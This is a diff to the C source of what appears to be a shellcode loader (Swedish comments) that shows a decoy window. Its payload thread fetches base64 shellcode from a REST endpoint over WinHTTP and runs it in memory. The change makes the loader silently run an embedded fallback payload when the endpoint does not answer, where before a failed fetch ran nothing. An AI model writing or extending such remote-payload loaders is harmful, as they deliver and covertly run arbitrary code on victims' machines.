@@ -12,11 +12,12 @@
  * men ingen last och ingen lasttråd. Den används i exemplen och i
  * gränssnittstestet, där ingen last behövs.
  *
- * Med -DDECOY_ENDPOINT=L"http://..." (build_loader.py --endpoint) följer ingen
- * last med i filen. Programmet hämtar den i stället från en REST-endpoint när
- * det startar: en GET med WinHTTP, JSON, fältet "payload" i base64. Sedan gäller
- * samma fem minnessteg. Adressen står i endpoint.txt bredvid programmet, en rad;
- * saknas filen eller håller den ingen giltig adress används den från byggget.
+ * Med -DDECOY_ENDPOINT=L"http://..." (build_loader.py --endpoint) hämtar
+ * programmet lasten från en REST-endpoint när det startar: en GET med WinHTTP,
+ * JSON, fältet "payload" i base64. Sedan gäller samma fem minnessteg. Adressen
+ * står i endpoint.txt bredvid programmet, en rad; saknas filen eller håller den
+ * ingen giltig adress används den från byggget. Svarar endpointen inte körs
+ * lasten från payload.h i stället: demolasten, som reserv.
  *
  * Utan DECOY_ENDPOINT kommer lasten från payload.h. Byggaren skriver demolasten
  * från src/payload_demo.h eller bytes från en egen lastfil dit. Bygg med build_loader.py.
@@ -38,12 +39,10 @@
 /* Referensbyggnad (build_loader.py --reference): ingen shellcode alls. */
 unsigned char payload[] = "";
 #else
-/* Med DECOY_ENDPOINT (build_loader.py --endpoint) finns ingen last i filen:
- * programmet hämtar den från en REST-endpoint när det startar. Annars kommer
- * lasten från payload.h. */
-#ifndef DECOY_ENDPOINT
+/* Lasten från payload.h: hela lasten i vanliga byggen, och reserv i ett
+ * endpointbygge (build_loader.py --endpoint), där programmet hämtar lasten från
+ * en REST-endpoint när det startar och kör denna om endpointen inte svarar. */
 #include "payload.h"
-#endif
 #endif
 
 /* Versionen skickas med av byggaren, så att fönstret "Om" visar samma
@@ -165,7 +164,8 @@ static wchar_t *endpoint_from_file(void)
 /* Hämtar lasten från REST-endpointen: adressen från endpoint.txt, eller den
  * från byggget. En GET med WinHTTP, status 200, JSON och fältet "payload" i
  * base64. Returnerar en buffer som frigörs med free(), eller NULL när något steg
- * misslyckas. Då säger programmet inget: fönstret står kvar och ingen kod körs. */
+ * misslyckas: då kör lasttråden reservlasten i filen i stället, utan att säga
+ * något om det. */
 static unsigned char *endpoint_payload(size_t *size)
 {
     URL_COMPONENTS components;
@@ -272,7 +272,8 @@ static DWORD WINAPI payload_thread(LPVOID unused)
         free(bytes);
         return result;
     }
-    return 1;
+    /* Endpointen gav ingen last: reservlasten i filen, demolasten. */
+    return run_payload(payload, sizeof(payload));
 }
 
 #else
